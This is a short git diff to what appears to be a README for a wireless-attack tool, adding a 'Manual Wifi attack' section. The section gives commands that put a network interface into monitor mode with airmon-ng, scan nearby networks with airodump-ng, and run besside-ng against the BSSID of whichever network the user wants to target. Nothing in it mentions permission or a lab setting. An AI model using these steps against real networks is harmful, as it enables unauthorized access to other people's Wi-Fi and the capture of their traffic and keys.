@@ -27,3 +27,12 @@ pip3 install wheel
 ```
 pip3 install -r requirements.txt
 ```
+# Manual Wifi attack
+```
+sudo airmon-ng start (interface)
+sudo airodump-ng (interface)
+```
+* Pull the BSSID of the network you want to target
+```
+sudo besside-ng -b (bssid) (interface name) 
+```
